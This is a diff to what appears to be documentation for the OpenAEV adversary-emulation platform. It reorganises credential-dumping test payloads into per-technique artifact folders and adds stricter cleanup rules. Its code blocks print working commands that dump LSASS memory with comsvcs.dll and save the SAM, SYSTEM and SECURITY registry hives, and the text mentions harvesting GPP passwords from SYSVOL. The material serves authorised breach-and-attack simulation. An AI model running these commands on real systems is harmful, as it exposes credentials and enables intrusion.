@@ -270,22 +270,24 @@ when you adapt the command.
   not print any `username`/`password`. Chain a separate offline extraction step,
   e.g. pypykatz on the collected `.dmp`, to turn the artifact into `credentials`).
   ```powershell
-  $o="C:\ProgramData\OpenAEV\artifacts"; New-Item -ItemType Directory -Force -Path $o | Out-Null
+  $o="C:\ProgramData\OpenAEV\artifacts\T1003.001"; New-Item -ItemType Directory -Force -Path $o | Out-Null
   $p=(Get-Process lsass).Id
   rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p "$o\lsass.dmp" full
   Write-Output "lsass_dump=$o\lsass.dmp size=$((Get-Item "$o\lsass.dmp").Length)"
   ```
-  Cleanup: `Remove-Item "C:\ProgramData\OpenAEV\artifacts\lsass.dmp" -Force -ErrorAction SilentlyContinue`.
+  Cleanup: `Remove-Item "C:\ProgramData\OpenAEV\artifacts\T1003.001" -Recurse -Force -ErrorAction SilentlyContinue`
+  (its own folder only).
 - **SAM / SYSTEM / SECURITY hive dump (T1003.002)** - `cmd`/`psh`, admin. Emits
   `file` (the three hive artifacts - NOT `credentials`: `reg save` writes files
   and prints only its own status. Extract secrets offline with the SYSTEM boot
   key, e.g. `secretsdump`, to get `credentials`).
   ```cmd
-  reg save HKLM\SAM %ProgramData%\OpenAEV\artifacts\sam.save /y
-  reg save HKLM\SYSTEM %ProgramData%\OpenAEV\artifacts\system.save /y
-  reg save HKLM\SECURITY %ProgramData%\OpenAEV\artifacts\security.save /y
+  mkdir %ProgramData%\OpenAEV\artifacts\T1003.002
+  reg save HKLM\SAM %ProgramData%\OpenAEV\artifacts\T1003.002\sam.save /y
+  reg save HKLM\SYSTEM %ProgramData%\OpenAEV\artifacts\T1003.002\system.save /y
+  reg save HKLM\SECURITY %ProgramData%\OpenAEV\artifacts\T1003.002\security.save /y
   ```
-  Cleanup: delete the three `.save` files.
+  Cleanup: `rmdir /s /q %ProgramData%\OpenAEV\artifacts\T1003.002` (its own folder only).
 - **GPP cleartext passwords in SYSVOL (T1552.006)** - `psh`. Emits `credentials`
   (parse BOTH `userName` and `cpassword` from the matched XML line - print the
   whole line so both are available; `cpassword` is the GPP static-AES blob, so
@@ -366,7 +368,8 @@ when you adapt the command.
   Cleanup: `Remove-PSDrive X -ErrorAction SilentlyContinue`.
 
 Every one of these is assume-breach validation: read-only recon, local dumps to
-`C:\ProgramData\OpenAEV\artifacts`, no C2, no persistence left behind. Extend the
+the payload's own folder under `C:\ProgramData\OpenAEV\artifacts` (section 7),
+no C2, no persistence left behind. Extend the
 catalog with the same discipline; never fall back to a lone "password guessing"
 action when a richer, technique-accurate payload fits.
 
@@ -396,6 +399,24 @@ For PowerShell modules, prefer `Get-Module -ListAvailable` (installed) over
 - be fault-tolerant (`-ErrorAction SilentlyContinue` in PowerShell, best-effort
   in CMD).
 
+**One folder per payload (xtm-one #4900).** The injects of a scenario often run
+at the same time on the same endpoints, so a payload never shares its working
+folder with another payload:
+
+- `command_content` writes only under its own folder, named after the technique
+  or the action: `C:\ProgramData\OpenAEV\artifacts\TECHNIQUE_ID\` (for example
+  `...\artifacts\T1197\`), or `TECHNIQUE_ID-SHORT_NAME` when two payloads
+  cover one technique; never directly in `artifacts\`, `OpenAEV\`, `ProgramData\`
+  or another folder other payloads use.
+- `cleanup_command` removes only that folder, or the exact files and objects the
+  command created. It NEVER removes recursively a parent folder shared with
+  other payloads (`Remove-Item -Recurse C:\ProgramData\OpenAEV-Test`,
+  `rmdir /s C:\ProgramData\OpenAEV\artifacts`): run beside another inject, it
+  deletes that inject's files mid-run and its result is wrong with no error.
+- The scenario healthcheck reports `ERROR overlapping_cleanup` when an enabled
+  inject's cleanup removes a folder another enabled inject on the same targets
+  uses at an overlapping delay.
+
 **Persistence rule:** persistence may be exercised but must be explicitly removed
 in cleanup.
 
@@ -405,7 +426,7 @@ in cleanup.
 
 | Status | Examples |
 |--------|----------|
-| **Allowed** | Local dump to `C:\\ProgramData\\OpenAEV\\artifacts\\...`, scheduled task creation (if removed), light obfuscation for detection testing |
+| **Allowed** | Local dump to the payload's own folder `C:\\ProgramData\\OpenAEV\\artifacts\\TECHNIQUE_ID\\...`, scheduled task creation (if removed), light obfuscation for detection testing |
 | **Forbidden** | Reverse shell, beacon, callback, real malicious binary, durable attacker capability |
 
 ---
